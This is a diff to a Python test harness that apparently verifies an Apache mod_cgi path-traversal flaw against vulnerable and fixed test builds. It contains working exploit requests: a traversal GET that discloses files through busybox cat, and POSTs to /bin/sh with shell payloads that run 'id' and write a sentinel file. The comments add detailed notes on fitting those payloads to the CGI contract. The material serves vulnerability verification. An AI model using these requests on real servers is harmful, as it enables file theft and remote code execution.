@@ -288,12 +288,18 @@ class P2Base(ServiceBase):
     # PATH_INFO is never argv ('End of script output before headers: cat',
     # run 50103365401 console), and a POST to /cgi-bin/sh was byte-silent
     # in runs 49997949984-50059754522.
-    # The control drives /bin/sh with a header-emitting script so the
-    # comparison distinguishes a cat-specific artifact from the mod_cgi
-    # body path on the pinned build (the 128-byte header-only responses
-    # from the cat probes, runs 50103365401-50136281126).
-    _sh_payload = (b'printf "Content-Type: text/plain\\r\\n\\r\\n"; '
-                   b"cat /etc/sovereign-image")
+    # The control drives /bin/sh as a CGI so the comparison distinguishes a
+    # cat-specific artifact from the mod_cgi body path (the 128-byte
+    # header-only observations of runs 50103365401-50136281126 were the
+    # fixture's own MAX_BODY truncation; run 50230063331 proved mod_cgi
+    # relays bodies once the reply fits the wire). CGI contract details the
+    # script must satisfy: it emits its own Content-Length, computed from
+    # the captured output, and a single printf emits headers AND body in
+    # one write — run 50230063331's empty-body 200s (raw_bytes=131) show
+    # that a separate printf-header + cat-body sequence races the
+    # header-scan flush on this static build.
+    _sh_payload = (b'o=$(cat /etc/sovereign-image);'
+                   b'printf "Content-Length: ${#o}\r\n\r\n"$o')
     probe = (b"POST /cgi-bin/sh HTTP/1.0\r\nContent-Length: "
              + str(len(_sh_payload)).encode() + b"\r\n\r\n" + _sh_payload)
     probe_want = MARKER_LINE
@@ -310,12 +316,17 @@ class P2VulnerableTests(P2Base):
 
     def test_traversal_disclosure_reads_a_pinned_file(self):
         # Oracle A (file disclosure): the .%2e traversal escapes the ScriptAlias
-        # and mod_cgi serves the marker file's CONTENT through busybox cat.
-        # Distinct shape from the RCE row; never counted as RCE anywhere.
+        # and mod_cgi serves a pinned file's CONTENT through busybox cat.
+        # The disclosure object is the header-wrapped /etc/sovereign-cgi frame:
+        # cat cannot emit CGI headers itself (the CGI contract, run
+        # 50230063331's 500 rows), so the staged frame starts with a header
+        # block and carries the same graded marker. Distinct shape from the
+        # RCE row AND from the non-traversal positive control; never counted
+        # as RCE anywhere.
         evidence = []
         for instance in [self.a, self.b]:
             self.enable(instance)
-            body = b"GET " + P2_CAT + b"/etc/sovereign-image HTTP/1.0\r\n\r\n"
+            body = b"GET " + P2_CAT + b"/etc/sovereign-cgi HTTP/1.0\r\n\r\n"
             status, reply = self.exploit(instance, bounded("P2 disclosure", body))
             self.assertEqual(status, b"HTTP/1.1 200 OK", "traversal disclosure failed")
             self.assertIn(MARKER_LINE, reply, "the marker content was not disclosed")
@@ -328,7 +339,14 @@ class P2VulnerableTests(P2Base):
 
     def test_traversal_shell_writes_the_host_read_sentinel(self):
         # Oracle B (RCE): the traversal executes /bin/sh writing the sentinel on
-        # the scratch tmpfs; the control channel reads it back host-side.
+        # the scratch tmpfs; the control channel reads it back host-side. Two
+        # legs because the 128-byte transaction bound cannot fit a payload
+        # that both redirects and emits a CGI-conformant response: the write
+        # leg is deliberately header-less — mod_cgi answers its 500
+        # CGI-contract error page while /bin/sh has ALREADY executed the
+        # redirect (the side effect, not the status, is the write leg's
+        # transaction) — and the read leg re-enters the SAME traversal shape
+        # to serve the uid frame with a script-computed Content-Length.
         evidence = []
         for instance in [self.a, self.b]:
             self.enable(instance)
@@ -336,7 +354,14 @@ class P2VulnerableTests(P2Base):
             payload = b"id>/scratch/rce-sentinel"
             body = (b"POST " + P2_SH + b" HTTP/1.0\r\nContent-Length: "
                     + str(len(payload)).encode() + b"\r\n\r\n" + payload)
-            status, reply = self.exploit(instance, bounded("P2 RCE", body))
+            status, reply = self.exploit(instance, bounded("P2 RCE write", body))
+            self.assertEqual(status, b"HTTP/1.1 500 Internal Server Error",
+                             "the header-less write leg must hit the CGI "
+                             "contract rejection, not any other error")
+            payload = (b'o=$(id);printf "Content-Length: ${#o}\r\n\r\n"$o')
+            body = (b"POST " + P2_SH + b" HTTP/1.0\r\nContent-Length: "
+                    + str(len(payload)).encode() + b"\r\n\r\n" + payload)
+            status, reply = self.exploit(instance, bounded("P2 RCE read", body))
             self.assertEqual(status, b"HTTP/1.1 200 OK", "traversal RCE failed")
             self.assertIn(b"uid=", reply, "the shell command produced no output")
             sentinel = self.sentinel(instance)
@@ -361,7 +386,7 @@ class P2ControlTests(P2Base):
         for instance in [self.a, self.b]:
             self.enable(instance)
             self.assertEqual(self.sentinel(instance), b"")
-            body = b"GET " + P2_CAT + b"/etc/sovereign-image HTTP/1.0\r\n\r\n"
+            body = b"GET " + P2_CAT + b"/etc/sovereign-cgi HTTP/1.0\r\n\r\n"
             status, reply = self.exploit(instance, bounded("P2 ctl", body))
             self.assertNotIn(MARKER_LINE, reply,
                              "the complete fix must not serve traversal content")
